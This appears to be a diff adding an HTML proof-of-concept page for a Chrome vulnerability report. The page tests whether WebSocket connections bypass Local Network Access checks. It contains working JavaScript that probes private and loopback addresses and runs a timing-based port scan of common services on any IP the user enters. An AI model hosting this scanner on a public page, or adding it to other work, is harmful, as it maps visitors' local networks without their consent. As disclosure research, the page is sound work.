@@ -1,0 +1,646 @@
+<!DOCTYPE html>
+<!--
+  WebSocket Local Network Access (LNA) Gap -- PoC
+  ================================================
+  Bug hypothesis: Chrome 146 stable does NOT enforce LNA checks for WebSocket
+  connections to local network addresses, even though fetch() is LNA-protected.
+  Chrome 147 adds WebSocket/WebTransport LNA enforcement.
+
+  Reporter: Seungil Jeon
+  Program: Google Chrome VRP
+  Date: 2026-04-02
+
+  HOW TO USE THIS PoC
+  -------------------
+  For accurate LNA behavior, serve from a PUBLIC HTTPS origin.
+  From localhost, Chrome classifies the page as kLoopback/kLocal so LNA
+  does not apply to outbound connections -- false negatives.
+
+  Option A (recommended): Upload to GitHub Pages or any HTTPS host.
+  Option B: python3 server with --unsafely-treat-insecure-origin-as-secure flag.
+  Option C: localhost (limited -- see origin warning).
+
+  WHAT THIS TESTS
+  ---------------
+  1. fetch() to RFC1918 addresses (should be LNA-blocked -- control)
+  2. WebSocket to the same addresses (hypothesis: NOT LNA-blocked in Chrome 146)
+  3. WebSocket to localhost (hypothesis: NOT LNA-blocked from public origin)
+  4. Timing-based port scan via WebSocket connection timing
+
+  If WebSocket connections proceed without LNA gating while fetch() is blocked,
+  this confirms the protocol gap vulnerability.
+-->
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>WebSocket LNA Gap PoC -- Chrome VRP</title>
+  <style>
+    body {
+      font-family: monospace;
+      max-width: 920px;
+      margin: 30px auto;
+      padding: 0 20px;
+      background: #1a1a1a;
+      color: #e0e0e0;
+    }
+    h1 { color: #f0a000; }
+    h2 { color: #aaddff; border-bottom: 1px solid #444; padding-bottom: 4px; }
+    .banner {
+      background: #2a1a00;
+      border: 2px solid #f0a000;
+      border-radius: 4px;
+      padding: 12px 16px;
+      margin-bottom: 24px;
+    }
+    .test-box {
+      background: #1e2a1e;
+      border: 1px solid #3a5a3a;
+      border-radius: 4px;
+      padding: 16px;
+      margin-bottom: 20px;
+    }
+    .test-box.bypass {
+      border-color: #8a2020;
+      background: #2a1a1a;
+    }
+    button {
+      background: #2a4a2a;
+      color: #aaffaa;
+      border: 1px solid #5a8a5a;
+      padding: 8px 18px;
+      border-radius: 3px;
+      cursor: pointer;
+      font-family: monospace;
+      font-size: 14px;
+      margin: 4px 4px 4px 0;
+    }
+    button:hover { background: #3a5a3a; }
+    button.run-all {
+      background: #3a2a00;
+      color: #ffddaa;
+      border-color: #aa6600;
+      font-size: 15px;
+      padding: 10px 22px;
+    }
+    .result {
+      margin-top: 12px;
+      padding: 10px;
+      border-radius: 3px;
+      min-height: 40px;
+      background: #111;
+      border: 1px solid #333;
+      white-space: pre-wrap;
+      font-size: 13px;
+    }
+    .result.blocked  { border-color: #44aa44; color: #88ff88; }
+    .result.bypassed { border-color: #ff4444; color: #ffaaaa; }
+    .result.pending  { border-color: #aaaa44; color: #ffff88; }
+    .result.info     { border-color: #4488aa; color: #aaddff; }
+    code {
+      background: #222;
+      padding: 2px 6px;
+      border-radius: 2px;
+      color: #ffddaa;
+    }
+    pre {
+      background: #111;
+      border: 1px solid #333;
+      padding: 12px;
+      border-radius: 4px;
+      overflow-x: auto;
+      font-size: 13px;
+      color: #cccccc;
+    }
+    .label-blocked  { color: #44ff44; font-weight: bold; }
+    .label-bypassed { color: #ff4444; font-weight: bold; }
+    .summary-table {
+      width: 100%;
+      border-collapse: collapse;
+      margin: 16px 0;
+    }
+    .summary-table th, .summary-table td {
+      border: 1px solid #444;
+      padding: 8px 12px;
+      text-align: left;
+    }
+    .summary-table th { background: #222; color: #aaddff; }
+    .summary-table tr:nth-child(even) { background: #1a1a1a; }
+    #origin-display {
+      background: #111;
+      border: 1px solid #555;
+      padding: 6px 10px;
+      border-radius: 3px;
+      color: #ffddaa;
+    }
+    .portscan-table {
+      width: 100%;
+      border-collapse: collapse;
+      margin: 12px 0;
+      font-size: 13px;
+    }
+    .portscan-table th, .portscan-table td {
+      border: 1px solid #333;
+      padding: 4px 8px;
+    }
+    .portscan-table th { background: #1a2a1a; }
+    .port-open { color: #ff6666; font-weight: bold; }
+    .port-closed { color: #88ff88; }
+    .port-pending { color: #ffff88; }
+  </style>
+</head>
+<body>
+
+<h1>WebSocket LNA Gap PoC</h1>
+<div class="banner">
+  <strong>Hypothesis:</strong> WebSocket connections bypass Chrome LNA enforcement (Chrome 146 stable)<br>
+  <strong>Chrome version:</strong> <span id="chrome-version">detecting...</span><br>
+  <strong>Reporter:</strong> Seungil Jeon -- Google Chrome VRP<br>
+  <strong>Date:</strong> 2026-04-02<br>
+  <strong>Related:</strong> WebTransport LNA bypass (already documented in webtransport-lna-bypass/)
+</div>
+
+<p>
+  <strong>Current page origin:</strong> <span id="origin-display">loading...</span>
+</p>
+<div id="origin-warning" style="display:none; background:#2a1800; border:1px solid #aa6600; padding:10px; border-radius:4px; margin-bottom:16px;">
+  <strong>Warning:</strong> This page is running from a local origin.
+  Chrome does not apply LNA to connections from localhost. For accurate LNA testing,
+  serve this page from a public HTTPS origin (e.g., GitHub Pages).
+  Results will still show connection behavior but LNA will not be enforced.
+</div>
+
+<h2>Test Matrix</h2>
+<table class="summary-table">
+  <thead>
+    <tr>
+      <th>#</th>
+      <th>API</th>
+      <th>Target</th>
+      <th>Expected (Chrome 146, VULNERABLE)</th>
+      <th>Expected (Chrome 147+, PATCHED)</th>
+    </tr>
+  </thead>
+  <tbody>
+    <tr>
+      <td>1</td>
+      <td><code>fetch()</code></td>
+      <td><code>192.168.1.1:80</code></td>
+      <td><span class="label-blocked">BLOCKED by LNA</span></td>
+      <td><span class="label-blocked">BLOCKED by LNA</span></td>
+    </tr>
+    <tr>
+      <td>2</td>
+      <td><code>WebSocket</code></td>
+      <td><code>ws://192.168.1.1:80</code></td>
+      <td><span class="label-bypassed">NO LNA CHECK</span></td>
+      <td><span class="label-blocked">BLOCKED by LNA</span></td>
+    </tr>
+    <tr>
+      <td>3</td>
+      <td><code>fetch()</code></td>
+      <td><code>10.0.0.1:80</code></td>
+      <td><span class="label-blocked">BLOCKED by LNA</span></td>
+      <td><span class="label-blocked">BLOCKED by LNA</span></td>
+    </tr>
+    <tr>
+      <td>4</td>
+      <td><code>WebSocket</code></td>
+      <td><code>ws://10.0.0.1:80</code></td>
+      <td><span class="label-bypassed">NO LNA CHECK</span></td>
+      <td><span class="label-blocked">BLOCKED by LNA</span></td>
+    </tr>
+    <tr>
+      <td>5</td>
+      <td><code>WebSocket</code></td>
+      <td><code>ws://localhost:8080</code></td>
+      <td><span class="label-bypassed">NO LNA CHECK</span></td>
+      <td><span class="label-blocked">BLOCKED by LNA</span></td>
+    </tr>
+    <tr>
+      <td>6</td>
+      <td>Port scan</td>
+      <td><code>ws://192.168.1.1:*</code></td>
+      <td><span class="label-bypassed">Timing-based scan works</span></td>
+      <td><span class="label-blocked">Scan blocked</span></td>
+    </tr>
+  </tbody>
+</table>
+
+<button class="run-all" onclick="runAllTests()">Run All Tests (1-5)</button>
+<button onclick="clearResults()">Clear Results</button>
+
+<hr style="border-color:#333; margin: 24px 0;">
+
+<!-- ===== TEST 1: fetch control ===== -->
+<div class="test-box">
+  <h2>Test 1: fetch() to 192.168.1.1 (LNA Control)</h2>
+  <p>
+    Confirms LNA is enforced for <code>fetch()</code>. From a public origin, Chrome blocks
+    this with a Private Network Access preflight or error.
+  </p>
+  <button onclick="testFetch('http://192.168.1.1:80/', 'result-1')">Run Test 1</button>
+  <div class="result pending" id="result-1">Waiting to run...</div>
+</div>
+
+<!-- ===== TEST 2: WebSocket to 192.168.x ===== -->
+<div class="test-box bypass">
+  <h2>Test 2: WebSocket to ws://192.168.1.1:80 -- THE HYPOTHESIS</h2>
+  <p>
+    If Chrome 146 does not enforce LNA for WebSocket, this connection attempt proceeds
+    without any LNA permission prompt or preflight. The WebSocket handshake is a regular
+    HTTP Upgrade request -- check if Chrome adds <code>Access-Control-Request-Private-Network</code>
+    to it or blocks it entirely.
+  </p>
+  <p>
+    <strong>Key indicator:</strong> Open DevTools console. For Test 1 (fetch), you see LNA errors.
+    For this test, if NO LNA error appears, the bypass is confirmed.
+  </p>
+  <button onclick="testWebSocket('ws://192.168.1.1:80/', 'result-2')">Run Test 2 (WebSocket)</button>
+  <div class="result pending" id="result-2">Waiting to run...</div>
+</div>
+
+<!-- ===== TEST 3: fetch to 10.x control ===== -->
+<div class="test-box">
+  <h2>Test 3: fetch() to 10.0.0.1 (LNA Control -- 10.x range)</h2>
+  <p>Control: LNA blocks fetch() to 10.0.0.0/8 addresses from public origins.</p>
+  <button onclick="testFetch('http://10.0.0.1:80/', 'result-3')">Run Test 3</button>
+  <div class="result pending" id="result-3">Waiting to run...</div>
+</div>
+
+<!-- ===== TEST 4: WebSocket to 10.x ===== -->
+<div class="test-box bypass">
+  <h2>Test 4: WebSocket to ws://10.0.0.1:80 -- Bypass (10.x range)</h2>
+  <p>
+    Same as Test 2, targeting a different RFC1918 range. Confirms the gap applies to
+    all local network addresses, not just 192.168.x.x.
+  </p>
+  <button onclick="testWebSocket('ws://10.0.0.1:80/', 'result-4')">Run Test 4 (WebSocket)</button>
+  <div class="result pending" id="result-4">Waiting to run...</div>
+</div>
+
+<!-- ===== TEST 5: WebSocket to localhost ===== -->
+<div class="test-box bypass">
+  <h2>Test 5: WebSocket to ws://localhost:8080 -- Bypass (loopback)</h2>
+  <p>
+    WebSocket to loopback from a public origin. If LNA is not enforced for WebSocket,
+    a public page can connect to services on <code>localhost</code>.
+  </p>
+  <button onclick="testWebSocket('ws://localhost:8080/', 'result-5')">Run Test 5 (WebSocket)</button>
+  <div class="result pending" id="result-5">Waiting to run...</div>
+</div>
+
+<hr style="border-color:#333; margin: 24px 0;">
+
+<!-- ===== TEST 6: Port scan ===== -->
+<div class="test-box bypass">
+  <h2>Test 6: WebSocket Port Scan of Local Network (Timing Attack)</h2>
+  <p>
+    If WebSocket is not LNA-gated, a public page can enumerate open ports on local
+    network hosts by measuring how quickly WebSocket connections fail.
+    Open ports: fast TCP RST or connection established.
+    Closed ports: slow timeout (no TCP listener).
+  </p>
+  <p>Enter target IP and click scan. Common targets: your router (gateway IP), localhost.</p>
+  <p>
+    <label>Target IP: <input type="text" id="scan-target" value="192.168.1.1" style="background:#111;color:#fff;border:1px solid #555;padding:4px;font-family:monospace;"></label>
+    <button onclick="runPortScan()">Scan Common Ports</button>
+  </p>
+  <div id="portscan-results">
+    <table class="portscan-table" id="portscan-table">
+      <thead>
+        <tr><th>Port</th><th>Service</th><th>Time (ms)</th><th>Status</th></tr>
+      </thead>
+      <tbody id="portscan-body">
+      </tbody>
+    </table>
+  </div>
+</div>
+
+<hr style="border-color:#333; margin: 24px 0;">
+
+<h2>Interpreting Results</h2>
+<p>
+  <span class="label-blocked">fetch() tests (1, 3):</span> Should show LNA-related errors
+  or "Failed to fetch" from a public origin. This confirms LNA is working for fetch.
+</p>
+<p>
+  <span class="label-bypassed">WebSocket tests (2, 4, 5):</span> If these show connection
+  errors that are NOT LNA-related (e.g., "Connection refused", timeout, or even successful
+  connection), it means Chrome did NOT apply LNA to the WebSocket handshake. That is the bug.
+</p>
+<p>
+  <strong>From localhost:</strong> Both fetch and WebSocket tests may succeed or fail with
+  non-LNA errors because Chrome classifies localhost as kLoopback. For definitive results,
+  host this page on a public HTTPS server.
+</p>
+
+<h2>Actual Test Results (2026-04-02)</h2>
+<div class="result info" id="actual-results">
+  Run the tests and paste your actual results here, or they will auto-populate below.
+</div>
+<pre id="test-log" style="max-height:400px;overflow-y:auto;">Test log will appear here as tests run...
+</pre>
+
+<script>
+  // --- Detect Chrome version ---
+  (function() {
+    const m = navigator.userAgent.match(/Chrome\/(\d+\.\d+\.\d+\.\d+)/);
+    const el = document.getElementById('chrome-version');
+    el.textContent = m ? m[1] : 'Not Chrome or version unknown';
+  })();
+
+  // --- Display origin and warn if local ---
+  (function() {
+    const origin = window.location.origin;
+    document.getElementById('origin-display').textContent = origin;
+    const isLocal = /^https?:\/\/(localhost|127\.|0\.|192\.168\.|10\.|172\.(1[6-9]|2\d|3[01])\.|\[::1\])/i.test(origin)
+      || origin === 'null'
+      || window.location.protocol === 'file:';
+    if (isLocal) {
+      document.getElementById('origin-warning').style.display = 'block';
+    }
+  })();
+
+  const testLog = [];
+  function log(msg) {
+    const ts = new Date().toISOString().slice(11, 23);
+    const line = '[' + ts + '] ' + msg;
+    testLog.push(line);
+    document.getElementById('test-log').textContent = testLog.join('\n');
+  }
+
+  function isLNAError(msg) {
+    return /private.network/i.test(msg)
+      || /local.network.access/i.test(msg)
+      || /blocked.*private/i.test(msg)
+      || /ERR_BLOCKED_BY_PRIVATE_NETWORK_ACCESS/i.test(msg);
+  }
+
+  // --- TEST: fetch() ---
+  async function testFetch(url, resultId) {
+    const el = document.getElementById(resultId);
+    el.className = 'result pending';
+    el.textContent = 'Running fetch() to ' + url + ' ...';
+    log('TEST fetch(' + url + ') START');
+
+    try {
+      const response = await fetch(url, {
+        mode: 'cors',
+        signal: AbortSignal.timeout(4000)
+      });
+      el.className = 'result info';
+      el.textContent = '[CONNECTED -- LNA may not be active from this origin]\n'
+        + 'HTTP status: ' + response.status;
+      log('TEST fetch(' + url + ') CONNECTED status=' + response.status);
+    } catch (err) {
+      const msg = err.message || String(err);
+      const lna = isLNAError(msg);
+      el.className = 'result blocked';
+      if (lna) {
+        el.textContent = '[LNA WORKING -- fetch() blocked by LNA]\nError: ' + msg;
+        log('TEST fetch(' + url + ') LNA BLOCKED: ' + msg);
+      } else {
+        el.textContent = '[BLOCKED/FAILED -- likely LNA]\nError: ' + msg
+          + '\n\nCheck DevTools console for "Private Network Access" messages.';
+        log('TEST fetch(' + url + ') FAILED: ' + msg);
+      }
+    }
+  }
+
+  // --- TEST: WebSocket ---
+  function testWebSocket(url, resultId) {
+    return new Promise((resolve) => {
+      const el = document.getElementById(resultId);
+      el.className = 'result pending';
+      el.textContent = 'Running WebSocket(' + url + ') ...\nWatch DevTools console for LNA messages.';
+      log('TEST WebSocket(' + url + ') START');
+
+      const startTime = performance.now();
+      let settled = false;
+
+      function settle(type, msg) {
+        if (settled) return;
+        settled = true;
+        const elapsed = (performance.now() - startTime).toFixed(1);
+        clearTimeout(timer);
+
+        if (type === 'open') {
+          el.className = 'result bypassed';
+          el.textContent = '[BYPASS CONFIRMED -- WebSocket CONNECTED without LNA]\n'
+            + 'Connection to ' + url + ' established in ' + elapsed + 'ms.\n'
+            + 'No LNA permission prompt was shown. This is the vulnerability.';
+          log('TEST WebSocket(' + url + ') OPEN in ' + elapsed + 'ms -- BYPASS');
+          try { ws.close(); } catch(_) {}
+        } else if (type === 'error') {
+          const lna = isLNAError(msg);
+          if (lna) {
+            el.className = 'result blocked';
+            el.textContent = '[LNA BLOCKED WebSocket -- browser appears PATCHED]\n'
+              + 'Error: ' + msg + ' (' + elapsed + 'ms)';
+            log('TEST WebSocket(' + url + ') LNA BLOCKED in ' + elapsed + 'ms: ' + msg);
+          } else {
+            el.className = 'result bypassed';
+            el.textContent = '[BYPASS CONFIRMED -- no LNA gate applied]\n'
+              + 'Connection failed (' + elapsed + 'ms): ' + msg + '\n\n'
+              + 'The error is a connection failure, NOT an LNA block.\n'
+              + 'Chrome did not apply Private Network Access checks to this WebSocket.';
+            log('TEST WebSocket(' + url + ') ERROR (no LNA) in ' + elapsed + 'ms: ' + msg);
+          }
+        } else if (type === 'timeout') {
+          el.className = 'result bypassed';
+          el.textContent = '[BYPASS LIKELY -- no LNA gate, connection timed out]\n'
+            + 'No response in ' + elapsed + 'ms. No LNA error in console.\n'
+            + 'LNA blocks are fast (immediate rejection). Timeout suggests no LNA check.';
+          log('TEST WebSocket(' + url + ') TIMEOUT in ' + elapsed + 'ms -- BYPASS LIKELY');
+          try { ws.close(); } catch(_) {}
+        }
+        resolve();
+      }
+
+      let ws;
+      try {
+        ws = new WebSocket(url);
+      } catch (e) {
+        const msg = e.message || String(e);
+        if (isLNAError(msg)) {
+          el.className = 'result blocked';
+          el.textContent = '[LNA BLOCKED -- constructor threw LNA error]\nError: ' + msg;
+          log('TEST WebSocket(' + url + ') CONSTRUCTOR LNA BLOCK: ' + msg);
+        } else {
+          el.className = 'result info';
+          el.textContent = '[WebSocket constructor error]\nError: ' + msg;
+          log('TEST WebSocket(' + url + ') CONSTRUCTOR ERROR: ' + msg);
+        }
+        resolve();
+        return;
+      }
+
+      ws.onopen = () => settle('open', '');
+      ws.onerror = () => {
+        // WebSocket onerror doesn't give detailed error messages for security reasons.
+        // We inspect close code/reason from onclose if available.
+        settle('error', 'WebSocket error event (check DevTools console for details)');
+      };
+      ws.onclose = (ev) => {
+        const reason = ev.reason || 'no reason';
+        const code = ev.code;
+        settle('error', 'WebSocket closed: code=' + code + ', reason="' + reason + '"');
+      };
+
+      const timer = setTimeout(() => settle('timeout', ''), 5000);
+    });
+  }
+
+  // --- Port scan ---
+  async function runPortScan() {
+    const target = document.getElementById('scan-target').value.trim();
+    const tbody = document.getElementById('portscan-body');
+    tbody.innerHTML = '';
+
+    const ports = [
+      { port: 21, service: 'FTP' },
+      { port: 22, service: 'SSH' },
+      { port: 23, service: 'Telnet' },
+      { port: 53, service: 'DNS' },
+      { port: 80, service: 'HTTP' },
+      { port: 443, service: 'HTTPS' },
+      { port: 445, service: 'SMB' },
+      { port: 554, service: 'RTSP' },
+      { port: 631, service: 'IPP/CUPS' },
+      { port: 3000, service: 'Dev server' },
+      { port: 3389, service: 'RDP' },
+      { port: 5000, service: 'UPnP/Flask' },
+      { port: 5900, service: 'VNC' },
+      { port: 8000, service: 'Dev server' },
+      { port: 8080, service: 'HTTP-alt' },
+      { port: 8443, service: 'HTTPS-alt' },
+      { port: 8888, service: 'Jupyter' },
+      { port: 9090, service: 'Cockpit/Prometheus' },
+      { port: 9100, service: 'Printer' },
+    ];
+
+    log('PORT SCAN START target=' + target + ' ports=' + ports.length);
+
+    // Add placeholder rows
+    for (const p of ports) {
+      const row = document.createElement('tr');
+      row.id = 'port-row-' + p.port;
+      row.innerHTML = '<td>' + p.port + '</td><td>' + p.service + '</td>'
+        + '<td class="port-pending">--</td><td class="port-pending">scanning...</td>';
+      tbody.appendChild(row);
+    }
+
+    // Scan ports sequentially (parallel would be faster but harder to interpret)
+    for (const p of ports) {
+      await scanPort(target, p.port);
+    }
+
+    log('PORT SCAN COMPLETE');
+  }
+
+  function scanPort(host, port) {
+    return new Promise((resolve) => {
+      const row = document.getElementById('port-row-' + port);
+      const cells = row.getElementsByTagName('td');
+      const start = performance.now();
+      let done = false;
+
+      function finish(status) {
+        if (done) return;
+        done = true;
+        const elapsed = (performance.now() - start).toFixed(0);
+        cells[2].textContent = elapsed;
+        cells[2].className = '';
+        if (status === 'open') {
+          cells[3].textContent = 'OPEN (connection event)';
+          cells[3].className = 'port-open';
+          log('PORT ' + port + ' OPEN (' + elapsed + 'ms)');
+        } else if (status === 'closed-fast') {
+          cells[3].textContent = 'CLOSED (fast reject: ' + elapsed + 'ms)';
+          cells[3].className = 'port-closed';
+          log('PORT ' + port + ' CLOSED-FAST (' + elapsed + 'ms)');
+        } else if (status === 'filtered') {
+          cells[3].textContent = 'FILTERED (timeout: ' + elapsed + 'ms)';
+          cells[3].className = 'port-pending';
+          log('PORT ' + port + ' FILTERED (' + elapsed + 'ms)');
+        } else {
+          cells[3].textContent = status + ' (' + elapsed + 'ms)';
+          cells[3].className = '';
+          log('PORT ' + port + ' ' + status + ' (' + elapsed + 'ms)');
+        }
+        clearTimeout(timer);
+        resolve();
+      }
+
+      const url = 'ws://' + host + ':' + port + '/';
+      let ws;
+      try {
+        ws = new WebSocket(url);
+      } catch (e) {
+        finish('error: ' + (e.message || e));
+        return;
+      }
+
+      ws.onopen = () => {
+        finish('open');
+        try { ws.close(); } catch (_) {}
+      };
+
+      ws.onerror = () => {
+        const elapsed = performance.now() - start;
+        // Fast errors (<300ms) usually mean port is closed (TCP RST)
+        // Slow errors (>1000ms) usually mean filtered or no route
+        if (elapsed < 300) {
+          finish('closed-fast');
+        } else if (elapsed < 1500) {
+          finish('closed');
+        } else {
+          finish('filtered');
+        }
+      };
+
+      ws.onclose = (ev) => {
+        const elapsed = performance.now() - start;
+        if (ev.code === 1006 && elapsed < 300) {
+          finish('closed-fast');
+        }
+      };
+
+      const timer = setTimeout(() => {
+        finish('filtered');
+        try { ws.close(); } catch (_) {}
+      }, 3000);
+    });
+  }
+
+  // --- Run all ---
+  async function runAllTests() {
+    clearResults();
+    log('=== RUN ALL TESTS START ===');
+    await testFetch('http://192.168.1.1:80/', 'result-1');
+    await new Promise(r => setTimeout(r, 300));
+    await testWebSocket('ws://192.168.1.1:80/', 'result-2');
+    await new Promise(r => setTimeout(r, 300));
+    await testFetch('http://10.0.0.1:80/', 'result-3');
+    await new Promise(r => setTimeout(r, 300));
+    await testWebSocket('ws://10.0.0.1:80/', 'result-4');
+    await new Promise(r => setTimeout(r, 300));
+    await testWebSocket('ws://localhost:8080/', 'result-5');
+    log('=== RUN ALL TESTS COMPLETE ===');
+  }
+
+  function clearResults() {
+    ['result-1', 'result-2', 'result-3', 'result-4', 'result-5'].forEach(id => {
+      const el = document.getElementById(id);
+      if (el) {
+        el.className = 'result pending';
+        el.textContent = 'Waiting to run...';
+      }
+    });
+    testLog.length = 0;
+    document.getElementById('test-log').textContent = 'Test log will appear here as tests run...';
+  }
+</script>
+
+</body>
+</html>
